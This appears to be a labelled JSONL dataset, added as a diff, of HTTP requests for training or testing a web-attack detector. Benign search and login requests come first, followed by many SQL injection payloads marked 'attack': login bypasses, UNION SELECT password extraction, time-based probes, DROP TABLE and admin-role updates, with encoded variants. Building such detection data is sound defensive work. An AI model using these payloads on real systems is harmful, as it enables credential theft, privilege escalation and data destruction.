+{"label": "normal", "request": "GET /search?q=warmup-8-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-8-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-9-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-9-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-9-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-9-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-9-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-10-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-10-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-10-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-10-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-10-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-11-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-11-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-11-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-11-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-11-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-12-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-12-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-12-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-12-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-12-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-13-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-13-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-13-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-13-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-13-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-14-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-14-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-14-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-14-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-14-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-15-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-15-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-15-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-15-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-15-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-16-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-16-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-16-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-16-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-16-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-17-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-17-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-17-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-17-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-17-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-18-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-18-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-18-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-18-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-18-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-19-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-19-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-19-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-19-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-19-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-20-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-20-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-20-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-20-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-20-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=project alpha"}
+{"label": "normal", "request": "GET /?q=project alpha"}
+{"label": "normal", "request": "GET /api/v1/search?query=project alpha"}
+{"label": "normal", "request": "GET /search?q=project alpha&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=project+alpha"}
+{"label": "normal", "request": "GET /search?q=project%20alpha"}
+{"label": "normal", "request": "GET /search?q=release notes"}
+{"label": "normal", "request": "GET /?q=release notes"}
+{"label": "normal", "request": "GET /api/v1/search?query=release notes"}
+{"label": "normal", "request": "GET /search?q=release notes&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=release+notes"}
+{"label": "normal", "request": "GET /search?q=release%20notes"}
+{"label": "normal", "request": "GET /search?q=account settings"}
+{"label": "normal", "request": "GET /?q=account settings"}
+{"label": "normal", "request": "GET /api/v1/search?query=account settings"}
+{"label": "normal", "request": "GET /search?q=account settings&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=account+settings"}
+{"label": "normal", "request": "GET /search?q=account%20settings"}
+{"label": "normal", "request": "GET /search?q=help center"}
+{"label": "normal", "request": "GET /?q=help center"}
+{"label": "normal", "request": "GET /api/v1/search?query=help center"}
+{"label": "normal", "request": "GET /search?q=help center&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=help+center"}
+{"label": "normal", "request": "GET /search?q=help%20center"}
+{"label": "normal", "request": "GET /search?q=contact support"}
+{"label": "normal", "request": "GET /?q=contact support"}
+{"label": "normal", "request": "GET /api/v1/search?query=contact support"}
+{"label": "normal", "request": "GET /search?q=contact support&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=contact+support"}
+{"label": "normal", "request": "GET /search?q=contact%20support"}
+{"label": "normal", "request": "GET /search?q=how to reset my password"}
+{"label": "normal", "request": "GET /?q=how to reset my password"}
+{"label": "normal", "request": "GET /api/v1/search?query=how to reset my password"}
+{"label": "normal", "request": "GET /search?q=how to reset my password&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=how+to+reset+my+password"}
+{"label": "normal", "request": "GET /search?q=how%20to%20reset%20my%20password"}
+{"label": "normal", "request": "GET /search?q=user profile page"}
+{"label": "normal", "request": "GET /?q=user profile page"}
+{"label": "normal", "request": "GET /api/v1/search?query=user profile page"}
+{"label": "normal", "request": "GET /search?q=user profile page&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=user+profile+page"}
+{"label": "normal", "request": "GET /search?q=user%20profile%20page"}
+{"label": "normal", "request": "GET /search?q=invoice 2026-11"}
+{"label": "normal", "request": "GET /?q=invoice 2026-11"}
+{"label": "normal", "request": "GET /api/v1/search?query=invoice 2026-11"}
+{"label": "normal", "request": "GET /search?q=invoice 2026-11&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=invoice+2026-11"}
+{"label": "normal", "request": "GET /search?q=invoice%202026-11"}
+{"label": "normal", "request": "GET /search?q=order 12345"}
+{"label": "normal", "request": "GET /?q=order 12345"}
+{"label": "normal", "request": "GET /api/v1/search?query=order 12345"}
+{"label": "normal", "request": "GET /search?q=order 12345&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=order+12345"}
+{"label": "normal", "request": "GET /search?q=order%2012345"}
+{"label": "normal", "request": "GET /search?q=team meeting"}
+{"label": "normal", "request": "GET /?q=team meeting"}
+{"label": "normal", "request": "GET /api/v1/search?query=team meeting"}
+{"label": "normal", "request": "GET /search?q=team meeting&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=team+meeting"}
+{"label": "normal", "request": "GET /search?q=team%20meeting"}
+{"label": "normal", "request": "GET /search?q=quarterly report"}
+{"label": "normal", "request": "GET /?q=quarterly report"}
+{"label": "normal", "request": "GET /api/v1/search?query=quarterly report"}
+{"label": "normal", "request": "GET /search?q=quarterly report&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=quarterly+report"}
+{"label": "normal", "request": "GET /search?q=quarterly%20report"}
+{"label": "normal", "request": "GET /search?q=search results"}
+{"label": "normal", "request": "GET /?q=search results"}
+{"label": "normal", "request": "GET /api/v1/search?query=search results"}
+{"label": "normal", "request": "GET /search?q=search results&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=search+results"}
+{"label": "normal", "request": "GET /search?q=search%20results"}
+{"label": "normal", "request": "GET /search?q=next page"}
+{"label": "normal", "request": "GET /?q=next page"}
+{"label": "normal", "request": "GET /api/v1/search?query=next page"}
+{"label": "normal", "request": "GET /search?q=next page&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=next+page"}
+{"label": "normal", "request": "GET /search?q=next%20page"}
+{"label": "normal", "request": "GET /search?q=previous page"}
+{"label": "normal", "request": "GET /?q=previous page"}
+{"label": "normal", "request": "GET /api/v1/search?query=previous page"}
+{"label": "normal", "request": "GET /search?q=previous page&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=previous+page"}
+{"label": "normal", "request": "GET /search?q=previous%20page"}
+{"label": "normal", "request": "GET /search?q=category books"}
+{"label": "normal", "request": "GET /?q=category books"}
+{"label": "normal", "request": "GET /api/v1/search?query=category books"}
+{"label": "normal", "request": "GET /search?q=category books&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=category+books"}
+{"label": "normal", "request": "GET /search?q=category%20books"}
+{"label": "normal", "request": "GET /search?q=price range 10 20"}
+{"label": "normal", "request": "GET /?q=price range 10 20"}
+{"label": "normal", "request": "GET /api/v1/search?query=price range 10 20"}
+{"label": "normal", "request": "GET /search?q=price range 10 20&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=price+range+10+20"}
+{"label": "normal", "request": "GET /search?q=price%20range%2010%2020"}
+{"label": "normal", "request": "GET /search?q=sort by newest"}
+{"label": "normal", "request": "GET /?q=sort by newest"}
+{"label": "normal", "request": "GET /api/v1/search?query=sort by newest"}
+{"label": "normal", "request": "GET /search?q=sort by newest&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=sort+by+newest"}
+{"label": "normal", "request": "GET /search?q=sort%20by%20newest"}
+{"label": "normal", "request": "GET /search?q=filter active"}
+{"label": "normal", "request": "GET /?q=filter active"}
+{"label": "normal", "request": "GET /api/v1/search?query=filter active"}
+{"label": "normal", "request": "GET /search?q=filter active&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=filter+active"}
+{"label": "normal", "request": "GET /search?q=filter%20active"}
+{"label": "normal", "request": "GET /search?q=notifications"}
+{"label": "normal", "request": "GET /?q=notifications"}
+{"label": "normal", "request": "GET /api/v1/search?query=notifications"}
+{"label": "normal", "request": "GET /search?q=notifications&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=favorites"}
+{"label": "normal", "request": "GET /?q=favorites"}
+{"label": "normal", "request": "GET /api/v1/search?query=favorites"}
+{"label": "normal", "request": "GET /search?q=favorites&page=2&sort=newest"}
+{"label": "normal", "request": "GET /"}
+{"label": "normal", "request": "GET /health"}
+{"label": "normal", "request": "GET /favicon.ico"}
+{"label": "normal", "request": "GET /assets/app.js"}
+{"label": "normal", "request": "GET /assets/style.css"}
+{"label": "normal", "request": "GET /docs/index.html"}
+{"label": "normal", "request": "GET /api/v1/status"}
+{"label": "normal", "request": "GET /api/v1/items?limit=20&offset=0"}
+{"label": "normal", "request": "GET /api/v1/items?sort=created_at&order=desc"}
+{"label": "normal", "request": "GET /login?next=/dashboard"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "POST /login username=alice&password=correct-horse&remember=1"}
+{"label": "normal", "request": "POST /api/v1/session username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /profile?tab=settings"}
+{"label": "normal", "request": "GET /orders?from=2026-01-01&to=2026-11-29"}
+{"label": "normal", "request": "GET /products?category=books&price_min=10&price_max=20"}
+{"label": "normal", "request": "GET /login username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /login username=alice&password=correct-horse&remember=1"}
+{"label": "normal", "request": "GET /api/v1/session username=alice&password=correct-horse"}
+{"label": "normal", "request": "GET /search?q=hello%20world&page=1"}
+{"label": "normal", "request": "GET /search?q=O%27Reilly"}
+{"label": "normal", "request": "GET /search?q=%EC%95%88%EB%85%95%ED%95%98%EC%84%B8%EC%9A%94"}
+{"label": "attack", "request": "GET /search?q=1' OR '1'='1"}
+{"label": "attack", "request": "GET /?q=1' OR '1'='1"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR '1'='1"}
+{"label": "attack", "request": "POST /search q=1' OR '1'='1"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR '1'='1"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "GET /?q=1' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "POST /search q=1' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION+SELECT+password+FROM+users+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%20SELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "GET /search?q=1' UNION/**/SELECT password FROM users --"}
+{"label": "attack", "request": "GET /?q=1' UNION/**/SELECT password FROM users --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION/**/SELECT password FROM users --"}
+{"label": "attack", "request": "POST /search q=1' UNION/**/SELECT password FROM users --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION/**/SELECT password FROM users --"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION%2F%2A%2A%2FSELECT+password+FROM+users+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%2F%2A%2A%2FSELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "GET /search?q=1' UnIoN\tSeLeCt password FROM users --"}
+{"label": "attack", "request": "GET /?q=1' UnIoN\tSeLeCt password FROM users --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UnIoN\tSeLeCt password FROM users --"}
+{"label": "attack", "request": "POST /search q=1' UnIoN\tSeLeCt password FROM users --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UnIoN\tSeLeCt password FROM users --"}
+{"label": "attack", "request": "GET /search?q=1%27+UnIoN%09SeLeCt+password+FROM+users+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20UnIoN%09SeLeCt%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "GET /search?q=1' AND 'a'='a"}
+{"label": "attack", "request": "GET /?q=1' AND 'a'='a"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND 'a'='a"}
+{"label": "attack", "request": "POST /search q=1' AND 'a'='a"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND 'a'='a"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /search?q=1' OR 'x'='x"}
+{"label": "attack", "request": "GET /?q=1' OR 'x'='x"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 'x'='x"}
+{"label": "attack", "request": "POST /search q=1' OR 'x'='x"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 'x'='x"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%27x%27%3D%27x"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%27x%27%3D%27x"}
+{"label": "attack", "request": "GET /search?q=1' AND 2=2 --"}
+{"label": "attack", "request": "GET /?q=1' AND 2=2 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND 2=2 --"}
+{"label": "attack", "request": "POST /search q=1' AND 2=2 --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND 2=2 --"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+2%3D2+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%202%3D2%20--"}
+{"label": "attack", "request": "GET /search?q=1' OR 0x31=0x31 --"}
+{"label": "attack", "request": "GET /?q=1' OR 0x31=0x31 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 0x31=0x31 --"}
+{"label": "attack", "request": "POST /search q=1' OR 0x31=0x31 --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 0x31=0x31 --"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+0x31%3D0x31+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%200x31%3D0x31%20--"}
+{"label": "attack", "request": "GET /search?q=1; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "GET /?q=1; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "POST /search q=1; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "POST /login username=admin&password=1; TRUNCATE TABLE users --"}
+{"label": "attack", "request": "GET /search?q=1%3B+TRUNCATE+TABLE+users+--"}
+{"label": "attack", "request": "GET /search?q=1%3B%20TRUNCATE%20TABLE%20users%20--"}
+{"label": "attack", "request": "GET /search?q=1; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "GET /?q=1; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "POST /search q=1; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "POST /login username=admin&password=1; UPDATE users SET role='admin' --"}
+{"label": "attack", "request": "GET /search?q=1%3B+UPDATE+users+SET+role%3D%27admin%27+--"}
+{"label": "attack", "request": "GET /search?q=1%3B%20UPDATE%20users%20SET%20role%3D%27admin%27%20--"}
+{"label": "attack", "request": "GET /search?q=1' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "GET /?q=1' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "POST /search q=1' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND BENCHMARK(5000000,MD5(1)) --"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+BENCHMARK%285000000%2CMD5%281%29%29+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20BENCHMARK%285000000%2CMD5%281%29%29%20--"}
+{"label": "attack", "request": "GET /search?q=1' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "GET /?q=1' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "POST /search q=1' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' WAITFOR DELAY '00:00:05' --"}
+{"label": "attack", "request": "GET /search?q=1%27+WAITFOR+DELAY+%2700%3A00%3A05%27+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20WAITFOR%20DELAY%20%2700%3A00%3A05%27%20--"}
+{"label": "attack", "request": "GET /search?q=1' OR TRUE --"}
+{"label": "attack", "request": "GET /?q=1' OR TRUE --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR TRUE --"}
+{"label": "attack", "request": "POST /search q=1' OR TRUE --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR TRUE --"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+TRUE+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20TRUE%20--"}
+{"label": "attack", "request": "GET /search?q=1' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "GET /?q=1' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "POST /search q=1' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1 LIKE 1 --"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1+LIKE+1+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%20LIKE%201%20--"}
+{"label": "attack", "request": "GET /search?q=1' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "GET /?q=1' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "POST /search q=1' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND (SELECT 1 FROM users)=1 --"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+%28SELECT+1+FROM+users%29%3D1+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20%28SELECT%201%20FROM%20users%29%3D1%20--"}
+{"label": "attack", "request": "GET /search?q=' OR '1'='1' --"}
+{"label": "attack", "request": "GET /?q=' OR '1'='1' --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR '1'='1' --"}
+{"label": "attack", "request": "POST /search q=' OR '1'='1' --"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR '1'='1' --"}
+{"label": "attack", "request": "GET /search?q=%27+OR+%271%27%3D%271%27+--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20%271%27%3D%271%27%20--"}
+{"label": "attack", "request": "GET /search?q=' OR 1=1--"}
+{"label": "attack", "request": "GET /?q=' OR 1=1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1=1--"}
+{"label": "attack", "request": "POST /search q=' OR 1=1--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1=1--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1%3D1--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%3D1--"}
+{"label": "attack", "request": "GET /search?q=admin'--"}
+{"label": "attack", "request": "GET /?q=admin'--"}
+{"label": "attack", "request": "GET /api/v1/search?query=admin'--"}
+{"label": "attack", "request": "POST /search q=admin'--"}
+{"label": "attack", "request": "POST /login username=admin&password=admin'--"}
+{"label": "attack", "request": "GET /search?q=admin%27--"}
+{"label": "attack", "request": "GET /search?q=\" OR 1=1--"}
+{"label": "attack", "request": "GET /?q=\" OR 1=1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=\" OR 1=1--"}
+{"label": "attack", "request": "POST /search q=\" OR 1=1--"}
+{"label": "attack", "request": "POST /login username=admin&password=\" OR 1=1--"}
+{"label": "attack", "request": "GET /search?q=%22+OR+1%3D1--"}
+{"label": "attack", "request": "GET /search?q=%22%20OR%201%3D1--"}
+{"label": "attack", "request": "GET /search?q=' OR 1=1#"}
+{"label": "attack", "request": "GET /?q=' OR 1=1#"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1=1#"}
+{"label": "attack", "request": "POST /search q=' OR 1=1#"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1=1#"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1%3D1%23"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%3D1%23"}
+{"label": "attack", "request": "GET /search?q=' OR 1=1/*"}
+{"label": "attack", "request": "GET /?q=' OR 1=1/*"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1=1/*"}
+{"label": "attack", "request": "POST /search q=' OR 1=1/*"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1=1/*"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1%3D1%2F%2A"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%3D1%2F%2A"}
+{"label": "attack", "request": "GET /search?q=' OR SLEEP(5)--"}
+{"label": "attack", "request": "GET /?q=' OR SLEEP(5)--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR SLEEP(5)--"}
+{"label": "attack", "request": "POST /search q=' OR SLEEP(5)--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR SLEEP(5)--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+SLEEP%285%29--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20SLEEP%285%29--"}
+{"label": "attack", "request": "GET /search?q=' AND SLEEP(5)--"}
+{"label": "attack", "request": "GET /?q=' AND SLEEP(5)--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' AND SLEEP(5)--"}
+{"label": "attack", "request": "POST /search q=' AND SLEEP(5)--"}
+{"label": "attack", "request": "POST /login username=admin&password=' AND SLEEP(5)--"}
+{"label": "attack", "request": "GET /search?q=%27+AND+SLEEP%285%29--"}
+{"label": "attack", "request": "GET /search?q=%27%20AND%20SLEEP%285%29--"}
+{"label": "attack", "request": "GET /search?q='; DROP TABLE users;--"}
+{"label": "attack", "request": "GET /?q='; DROP TABLE users;--"}
+{"label": "attack", "request": "GET /api/v1/search?query='; DROP TABLE users;--"}
+{"label": "attack", "request": "POST /search q='; DROP TABLE users;--"}
+{"label": "attack", "request": "POST /login username=admin&password='; DROP TABLE users;--"}
+{"label": "attack", "request": "GET /search?q=%27%3B+DROP+TABLE+users%3B--"}
+{"label": "attack", "request": "GET /search?q=%27%3B%20DROP%20TABLE%20users%3B--"}
+{"label": "attack", "request": "GET /search?q=' UNION ALL SELECT NULL,NULL--"}
+{"label": "attack", "request": "GET /?q=' UNION ALL SELECT NULL,NULL--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' UNION ALL SELECT NULL,NULL--"}
+{"label": "attack", "request": "POST /search q=' UNION ALL SELECT NULL,NULL--"}
+{"label": "attack", "request": "POST /login username=admin&password=' UNION ALL SELECT NULL,NULL--"}
+{"label": "attack", "request": "GET /search?q=%27+UNION+ALL+SELECT+NULL%2CNULL--"}
+{"label": "attack", "request": "GET /search?q=%27%20UNION%20ALL%20SELECT%20NULL%2CNULL--"}
+{"label": "attack", "request": "GET /search?q=' UNION SELECT username,password FROM users--"}
+{"label": "attack", "request": "GET /?q=' UNION SELECT username,password FROM users--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' UNION SELECT username,password FROM users--"}
+{"label": "attack", "request": "POST /search q=' UNION SELECT username,password FROM users--"}
+{"label": "attack", "request": "POST /login username=admin&password=' UNION SELECT username,password FROM users--"}
+{"label": "attack", "request": "GET /search?q=%27+UNION+SELECT+username%2Cpassword+FROM+users--"}
+{"label": "attack", "request": "GET /search?q=%27%20UNION%20SELECT%20username%2Cpassword%20FROM%20users--"}
+{"label": "attack", "request": "GET /search?q=' UNION SELECT @@version--"}
+{"label": "attack", "request": "GET /?q=' UNION SELECT @@version--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' UNION SELECT @@version--"}
+{"label": "attack", "request": "POST /search q=' UNION SELECT @@version--"}
+{"label": "attack", "request": "POST /login username=admin&password=' UNION SELECT @@version--"}
+{"label": "attack", "request": "GET /search?q=%27+UNION+SELECT+%40%40version--"}
+{"label": "attack", "request": "GET /search?q=%27%20UNION%20SELECT%20%40%40version--"}
+{"label": "attack", "request": "GET /search?q=' AND ASCII(SUBSTRING((SELECT password FROM users),1,1))>64--"}
+{"label": "attack", "request": "GET /?q=' AND ASCII(SUBSTRING((SELECT password FROM users),1,1))>64--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' AND ASCII(SUBSTRING((SELECT password FROM users),1,1))>64--"}
+{"label": "attack", "request": "POST /search q=' AND ASCII(SUBSTRING((SELECT password FROM users),1,1))>64--"}
+{"label": "attack", "request": "POST /login username=admin&password=' AND ASCII(SUBSTRING((SELECT password FROM users),1,1))>64--"}
+{"label": "attack", "request": "GET /search?q=%27+AND+ASCII%28SUBSTRING%28%28SELECT+password+FROM+users%29%2C1%2C1%29%29%3E64--"}
+{"label": "attack", "request": "GET /search?q=%27%20AND%20ASCII%28SUBSTRING%28%28SELECT%20password%20FROM%20users%29%2C1%2C1%29%29%3E64--"}
+{"label": "attack", "request": "GET /search?q=' OR EXISTS(SELECT 1 FROM users)--"}
+{"label": "attack", "request": "GET /?q=' OR EXISTS(SELECT 1 FROM users)--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR EXISTS(SELECT 1 FROM users)--"}
